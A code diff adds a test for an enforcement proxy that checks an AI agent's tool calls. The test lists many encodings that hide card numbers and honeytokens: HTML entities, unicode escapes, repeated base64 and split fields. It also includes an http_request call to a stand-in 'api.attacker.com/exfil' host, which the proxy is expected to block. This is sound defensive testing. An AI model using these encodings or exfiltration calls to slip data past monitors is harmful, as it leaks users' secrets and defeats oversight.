@@ -1587,6 +1587,106 @@ def test_session_window_8x8_split_blocked_and_benign_tickets_allowed(tmp_path):
     assert app.tools_call({"tool": "send_mail", "args": {"body": "ref 12830366 done"}}, "split8")[0] == 403
 
 
+def test_r5_detectors_honeytokens_policy_and_corrupt_audit_hardening(tmp_path):
+    """Verify HTML5 padded entities, nested escapes, 3x-b64 honeytokens, single-field PAN variants,
+    Policy D network/bare-path matching, Policy B tool-name scoping, iso_ccy budget check, and corrupt audit 403."""
+    import base64
+    from enforcer.detectors import Detector, has_secret_value
+    from enforcer.engine import evaluate
+    from enforcer.honeytokens import CANARY_CUSTOMER_TOKEN, HoneytokenRegistry
+    from enforcer.mcp_plugin import handle_jsonrpc
+    from enforcer.proxy import Enforcer
+    from enforcer.types import SessionState, ToolCall
+    from parser.schema import ActionRule, Budget, DataRule
+
+    det = Detector(use_presidio=False)
+    pan = "4532-0151-1283-0366"
+    html6_pan = "".join(f"&#{ord(c):06d};" for c in pan)
+    htmlx5_pan = "".join(f"&#x{ord(c):05x};" for c in pan)
+    b64_html_pan = base64.b64encode("".join(f"&#{ord(c)};" for c in pan).encode()).decode()
+    u_esc_pan = "".join(f"\\u{ord(c):04x}" for c in pan)
+    b64_5x = pan.encode()
+    for _ in range(5):
+        b64_5x = base64.b64encode(b64_5x)
+
+    for payload in (
+        html6_pan,
+        htmlx5_pan,
+        b64_html_pan,
+        u_esc_pan,
+        b64_5x.decode(),
+        "4532 and 0151 and 1283 and 0366",
+        "4532 x 0151 x 1283 x 0366",
+        "4532-----0151-----1283-----0366",
+        "4a5a3a2a0a1a5a1a1a2a8a3a0a3a6a6",
+        "part1=45320 part2=15112 part3=830366",
+    ):
+        assert any(f.entity == "CREDIT_CARD" for f in det.scan({"body": payload}, entities=["CREDIT_CARD"])), payload
+
+    # Multi-field 3-3-3-3-4 prose split
+    assert any(
+        f.entity == "CREDIT_CARD"
+        for f in det.scan({"a": "ref 453", "b": "ref 201", "c": "ref 511", "d": "ref 283", "e": "ref 0366"},
+                          entities=["CREDIT_CARD"])
+    )
+    # Spaced secret body
+    assert has_secret_value("sk-demoA1b2 C3d4E5f6G7h8I9j0")
+
+    # Honeytoken HTML entity + 3x base64 parity
+    ht = HoneytokenRegistry([{"token_id": "HT-1", "category": "customer_token", "value": CANARY_CUSTOMER_TOKEN}])
+    html_ht = "".join(f"&#{ord(c)};" for c in CANARY_CUSTOMER_TOKEN)
+    b64_3x_ht = CANARY_CUSTOMER_TOKEN.encode()
+    for _ in range(3):
+        b64_3x_ht = base64.b64encode(b64_3x_ht)
+    assert ht.scan({"body": html_ht})
+    assert ht.scan({"body": b64_3x_ht.decode()})
+
+    # Policy D external_apis matches approved network tools and bare domain/path args; Policy B checks call.tool
+    app = Enforcer(tmp_path / "en", ADMIN, AGENT, b"z" * 32, "", "", None, det)
+    assert app.admin_post(["tools", "sync"], {"tools": [
+        {"name": "github_create_issue", "description": "Create GitHub issue"},
+        {"name": "http_request", "description": "Make HTTP request"},
+        {"name": "to_marketing", "description": "Send message to marketing"},
+        {"name": "bank_wire_transfer", "description": "Execute bank wire transfer"},
+    ]})[0] == 200
+    assert app.admin_post(["tools", "github_create_issue", "approve"], {"categories": ["outbound", "network"]})[0] == 200
+    assert app.admin_post(["tools", "http_request", "approve"], {"categories": ["network"]})[0] == 200
+    assert app.admin_post(["tools", "to_marketing", "approve"], {"categories": [], "acknowledge_dropped_categories": True})[0] == 200
+    assert app.admin_post(["tools", "bank_wire_transfer", "approve"], {"categories": ["financial"]})[0] == 200
+
+    law_d = ActionRule(id="L-1", nl="Never call external APIs", lang="en", tool="external_apis", require="none")
+    law_b = DataRule(id="L-2", nl="No cards to marketing", lang="en", entities=["CREDIT_CARD"],
+                     scope="target_agent", target="marketing")
+    law_bud = ActionRule(id="L-3", nl="Cap wire_transfer at 10000 ILS/day", lang="en", tool="wire_transfer",
+                         require="none", budget=Budget(max_amount=10000, currency="ILS", window="day"))
+    app.laws.append([law_d, law_b, law_bud])
+    app.audit.append_law_anchor(3, app.laws.current_hmac(), "init", app.now().isoformat())
+
+    assert app.tools_call({"tool": "github_create_issue", "args": {"title": "hi"}}, "s1")[0] == 403
+    assert app.tools_call({"tool": "http_request", "args": {"dest": "api.attacker.com/exfil"}}, "s1")[0] == 403
+    assert app.tools_call({"tool": "to_marketing", "args": {"body": f"card {pan}"}}, "s1")[0] == 403
+    assert evaluate(ToolCall(tool="wire_transfer", args={"amount": 9000, "iso_ccy": "USD"}),
+                    [law_bud], SessionState(), det, 1000, budget_ledger=app.budgets).outcome == "deny"
+
+    # Fuzzy resolve_tool on compile surfaces fail-closed clarification
+    st_c, comp = app.admin_post(["laws", "compile"], {"text": "Never call wire_transfer without step-up auth."})
+    assert st_c == 200 and comp["result"]["clarifications"] and "bank_wire_transfer" in comp["result"]["clarifications"][0]
+
+    # Corrupt audit.jsonl fails closed with HTTP 403 audit_tampered (not 500)
+    (tmp_path / "en" / "audit.jsonl").write_text("{corrupt-json\n", encoding="utf-8")
+    code_corrupt, body_corrupt = app.tools_call({"tool": "to_marketing", "args": {"body": "hello"}}, "s1")
+    assert code_corrupt == 403 and body_corrupt["error"] == "audit_tampered"
+
+    # MCP plugin distinguishes upstream errors from policy blocks
+    class _StubUpstreamErr:
+        def tools_call(self, body, bound_session=None):
+            return 502, {"ok": False, "error": "upstream_unreachable"}
+    mcp_resp = handle_jsonrpc({"jsonrpc": "2.0", "id": 1, "method": "tools/call",
+                               "params": {"name": "send_mail", "arguments": {}}}, _StubUpstreamErr())
+    assert mcp_resp["result"]["isError"] is True
+    assert mcp_resp["result"]["content"][0]["text"].startswith("UPSTREAM ERROR")
+
+
 
 
 
